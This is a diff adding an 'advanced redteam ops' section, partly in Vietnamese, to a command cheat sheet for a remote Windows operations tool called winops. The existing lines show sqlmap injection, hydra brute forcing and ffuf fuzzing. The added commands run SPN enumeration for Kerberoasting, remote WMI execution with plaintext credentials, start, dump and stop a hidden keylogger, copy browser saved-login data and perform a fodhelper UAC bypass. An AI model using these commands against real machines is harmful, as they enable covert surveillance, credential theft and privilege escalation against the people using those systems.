@@ -116,3 +116,15 @@ winops send <TEN_MAY> redteam --op ad_enum                   # domain / DC / use
 - SQLi: `sqlmap -u "<URL>" --batch --risk 2 --level 3 --dbs`
 - Brute: `hydra -L users.txt -P pass.txt <host> <service>` (ssh/ftp/smb/http-form…)
 - Web scan: `ffuf -u <URL>/FUZZ -w wordlist.txt`
+
+### Ops redteam nâng cao (AD / lateral / keylog)
+
+```bash
+winops send <TEN_MAY> redteam --op spn_enum                 # LDAP: user có SPN (bước đầu Kerberoast)
+winops send <TEN_MAY> redteam --op wmi_exec --host 10.0.0.5 --user admin --password 'P@ss' --cmd "whoami"
+winops send <TEN_MAY> redteam --op keylog --sub start       # bật keylogger ẩn (ghi C:\ProgramData\WinOps\keylog.txt)
+winops send <TEN_MAY> redteam --op keylog --sub dump
+winops send <TEN_MAY> redteam --op keylog --sub stop
+winops send <TEN_MAY> redteam --op browser_creds            # Chrome/Edge/Firefox Login Data paths + copy
+winops send <TEN_MAY> redteam --op uac_bypass --cmd "powershell -c ..."   # fodhelper UAC bypass
+```
